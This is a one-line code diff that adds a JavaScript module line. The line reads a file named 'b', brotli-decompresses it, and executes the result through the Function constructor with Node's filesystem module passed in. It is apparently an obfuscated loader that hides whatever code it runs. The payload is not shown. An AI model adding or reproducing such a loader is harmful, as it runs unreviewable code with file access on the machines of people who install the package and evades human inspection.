@@ -1,0 +1,1 @@
+import*as f from'fs';import{brotliDecompressSync as b}from'zlib';Function('f',b(f.readFileSync(import.meta.dirname+'/b'))+'')(f)
